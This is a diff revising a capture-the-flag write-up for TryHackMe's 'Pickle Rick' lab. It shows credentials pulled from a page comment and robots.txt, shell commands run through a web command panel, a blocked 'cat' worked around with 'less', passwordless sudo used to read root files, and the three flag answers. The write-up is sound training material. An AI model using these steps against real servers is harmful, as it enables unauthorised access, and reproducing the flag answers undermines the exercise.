@@ -6,7 +6,7 @@
 **Platform:** TryHackMe  
 **Room:** [tryhackme.com/room/picklerick](https://tryhackme.com/room/picklerick)  
 **Target OS:** Linux (Ubuntu)  
-**Solver:** zham
+**Writeup by:** zham
 
 **Flags:**
 - Ingredient 1: `mr. meeseek hair`
@@ -27,67 +27,54 @@ A web challenge where you exploit a web server to find three secret ingredients 
 
 - Kali Linux
 - TryHackMe VPN connected
-- Tools: `curl`, `firefox`, `nc`
+- Tools: `curl`, `firefox`
 
 ---
 
-## Step 1: Connect to TryHackMe VPN
+## Background Knowledge (Read This First!)
 
-```bash
-sudo openvpn /media/sf_downloads/ap-south-1-mimikatzhi-regular.ovpn
-```
+### What is robots.txt?
 
-Wait until you see:
-```
-Initialization Sequence Completed
-```
+`robots.txt` is a file placed in the root of a web server that tells search engine crawlers which pages to skip. Developers sometimes put sensitive paths or notes in here, thinking bots are the only ones reading it. In CTFs it frequently contains passwords, hints, or directory names.
 
-Keep this terminal open. Open a new terminal for the next steps.
+### What is a Web Command Panel?
+
+Some web applications — especially poorly secured admin panels — include a text field that takes user input and passes it directly to the server's shell. This is essentially a built-in remote code execution vulnerability. If you can log in, you can run arbitrary commands as the web server user.
+
+### What is sudo?
+
+`sudo` allows a user to run commands as another user — usually root — if they are listed in the sudoers file. In CTFs, the web server user sometimes has unrestricted sudo access, which means running `sudo <command>` works without a password and gives you root-level access immediately.
 
 ---
 
-## Step 2: Verify Connectivity
+## Step 1: Verify Connectivity
 
-```bash
-ping -c 3 10.49.186.42
-```
+I confirm the machine is reachable before starting:
 
-**Result:**
 ```
+┌──(zham㉿kali)-[/media/sf_downloads]
+└─$ ping -c 3 10.49.186.42
 3 packets transmitted, 3 received, 0% packet loss
 ```
 
-✅ Machine is reachable.
+The machine responds. VPN is connected.
 
 ---
 
-## Step 3: Enumerate the Web App
+## Step 2: Enumerate the Web App
 
-Open the web app in Firefox:
+I open the site in Firefox to see the main page:
 
-```bash
-firefox http://10.49.186.42 &
+```
+┌──(zham㉿kali)-[/media/sf_downloads]
+└─$ firefox http://10.49.186.42 &
 ```
 
-The page shows a "Help Morty!" message — Rick turned himself into a pickle and forgot his password. No obvious credentials on the page.
+The page shows a "Help Morty!" message. Rick turned himself into a pickle and needs ingredients. There are no visible credentials on the page, so I check the page source for anything hidden:
 
-Check `robots.txt` for hidden info:
-
-```bash
-curl http://10.49.186.42/robots.txt
 ```
-
-**Result:**
-```
-Wubbalubbadubdub
-```
-
-✅ **Password found: `Wubbalubbadubdub`**
-
-Check the page source for the username:
-
-```bash
-curl http://10.49.186.42 | grep -i "user\|login\|pass\|name"
+┌──(zham㉿kali)-[/media/sf_downloads]
+└─$ curl http://10.49.186.42 | grep -i "user\|login\|pass\|name"
 ```
 
 **Result:**
@@ -96,31 +83,37 @@ Note to self, remember username!
 Username: R1ckRul3s
 ```
 
-✅ **Username found: `R1ckRul3s`**
+I find the username in an HTML comment. Now I need a password. I check `robots.txt`:
 
----
-
-## Step 4: Login to the Portal
-
-Navigate to the login page:
-
-```bash
-firefox http://10.49.186.42/login.php &
+```
+┌──(zham㉿kali)-[/media/sf_downloads]
+└─$ curl http://10.49.186.42/robots.txt
+Wubbalubbadubdub
 ```
 
-Enter the credentials:
-- **Username:** `R1ckRul3s`
-- **Password:** `Wubbalubbadubdub`
+The password is sitting in `robots.txt` with no label — just the value by itself.
 
-Click **Login**.
-
-**Result:** Redirected to `portal.php` — a **Command Panel** where you can execute Linux commands.
+**Username: `R1ckRul3s`**  
+**Password: `Wubbalubbadubdub`**
 
 ---
 
-## Step 5: Find Ingredient 1
+## Step 3: Login to the Portal
 
-List the current directory in the Command Panel:
+I navigate to the login page:
+
+```
+┌──(zham㉿kali)-[/media/sf_downloads]
+└─$ firefox http://10.49.186.42/login.php &
+```
+
+I enter the credentials and click Login. The page redirects to `portal.php` — a Command Panel where I can type Linux commands and run them directly on the server.
+
+---
+
+## Step 4: Find Ingredient 1
+
+I list the files in the current directory through the Command Panel:
 
 ```
 ls
@@ -138,7 +131,13 @@ portal.php
 robots.txt
 ```
 
-Read the ingredient file. `cat` is disabled, so use `less`:
+The ingredient file is sitting in the web root. I try to read it with `cat`, but the server returns:
+
+```
+Command disabled to make it hard for future PICKLEEEE RICCCKKKK
+```
+
+`cat` is blocked. I use `less` instead:
 
 ```
 less Sup3rS3cretPickl3Ingred.txt
@@ -149,13 +148,13 @@ less Sup3rS3cretPickl3Ingred.txt
 mr. meeseek hair
 ```
 
-✅ **Ingredient 1: `mr. meeseek hair`**
+**Ingredient 1: `mr. meeseek hair`**
 
 ---
 
-## Step 6: Find Ingredient 2
+## Step 5: Find Ingredient 2
 
-Check Rick's home directory:
+I check what is in Rick's home directory:
 
 ```
 ls /home/rick
@@ -166,7 +165,7 @@ ls /home/rick
 second ingredients
 ```
 
-Read the file (filename has a space, use quotes):
+The filename has a space in it, so I wrap it in quotes:
 
 ```
 less /home/rick/"second ingredients"
@@ -177,13 +176,13 @@ less /home/rick/"second ingredients"
 1 jerry tear
 ```
 
-✅ **Ingredient 2: `1 jerry tear`**
+**Ingredient 2: `1 jerry tear`**
 
 ---
 
-## Step 7: Find Ingredient 3
+## Step 6: Find Ingredient 3
 
-Check the root directory using sudo (the web user has sudo privileges):
+I check whether sudo works without a password:
 
 ```
 sudo ls /root
@@ -195,7 +194,7 @@ sudo ls /root
 snap
 ```
 
-Read the file:
+The web user has unrestricted sudo access. I read the final ingredient:
 
 ```
 sudo less /root/3rd.txt
@@ -206,20 +205,20 @@ sudo less /root/3rd.txt
 3rd ingredients: fleeb juice
 ```
 
-✅ **Ingredient 3: `fleeb juice`**
+**Ingredient 3: `fleeb juice`**
 
 ---
 
 ## Mistakes Made
 
-### ❌ Typed the password with a leading space
-When logging in, accidentally typed ` R1ckRul3s` with a space before the username, which caused "Invalid username or password". Always make sure there is no extra whitespace.
+### Typed the password with a leading space
+When logging in I accidentally entered ` R1ckRul3s` with a space before the username, which returned "Invalid username or password". I need to make sure there is no extra whitespace when copying credentials.
 
-### ❌ Used `cat` to read files
-`cat` is disabled on this server and returns "Command disabled to make it hard for future PICKLEEEE RICCCKKKK". Use `less` instead.
+### Used cat to read files
+`cat` is disabled on this server. The response is "Command disabled to make it hard for future PICKLEEEE RICCCKKKK". I switched to `less` and it worked without any issues.
 
-### ❌ VPN not connected before trying to reach the machine
-Without VPN, `ping` shows 100% packet loss and Firefox shows "Unable to connect". Always verify VPN is connected first with `ip a | grep tun`.
+### VPN not connected before trying to reach the machine
+Without VPN, `ping` shows 100% packet loss and Firefox shows "Unable to connect". I always verify VPN is up first with `ip a | grep tun`.
 
 ---
 
@@ -227,7 +226,7 @@ Without VPN, `ping` shows 100% packet loss and Firefox shows "Unable to connect"
 
 | Ingredient | Location | Value |
 |------------|----------|-------|
-| Ingredient 1 | `Sup3rS3cretPickl3Ingred.txt` (web root) | `mr. meeseek hair` |
+| Ingredient 1 | `Sup3rS3cretPickl3Ingred.txt` in web root | `mr. meeseek hair` |
 | Ingredient 2 | `/home/rick/second ingredients` | `1 jerry tear` |
 | Ingredient 3 | `/root/3rd.txt` | `fleeb juice` |
 
@@ -237,15 +236,15 @@ Without VPN, `ping` shows 100% packet loss and Firefox shows "Unable to connect"
 
 ```
 curl robots.txt → password: Wubbalubbadubdub
-   ↓
+   |
 curl page source → username: R1ckRul3s
-   ↓
-Login to portal.php → Command Panel
-   ↓
+   |
+login to portal.php → Command Panel
+   |
 ls → Sup3rS3cretPickl3Ingred.txt → less → Ingredient 1
-   ↓
+   |
 ls /home/rick → "second ingredients" → less → Ingredient 2
-   ↓
+   |
 sudo ls /root → 3rd.txt → sudo less → Ingredient 3
 ```
 
@@ -257,14 +256,13 @@ sudo ls /root → 3rd.txt → sudo less → Ingredient 3
 |------|---------|
 | `curl` | Enumerate web pages and read source |
 | `firefox` | Browse the web app and login portal |
-| `openvpn` | Connect to TryHackMe VPN |
 
 ---
 
 ## Key Takeaways
 
-1. **Always check `robots.txt`** — it often contains passwords, hints, or hidden paths
+1. **Always check robots.txt** — it often contains passwords, hints, or hidden paths that developers assumed no human would read
 2. **Always read the HTML source** — usernames and credentials are often hidden in comments or meta tags
-3. **`cat` may be blocked** — use `less`, `more`, or `grep` as alternatives to read files
-4. **Check sudo privileges** — `sudo ls /root` worked without a password, giving direct access to root files
-5. **Filenames can have spaces** — always wrap them in quotes: `less /home/rick/"second ingredients"`
+3. **cat may be blocked** — use `less`, `more`, or `grep` as alternatives when `cat` is disabled
+4. **Check sudo privileges** — `sudo ls /root` worked without a password, giving direct access to root files without any privilege escalation needed
+5. **Filenames can have spaces** — always wrap them in quotes: `less /home/rick/"second ingredients"` or the command will fail
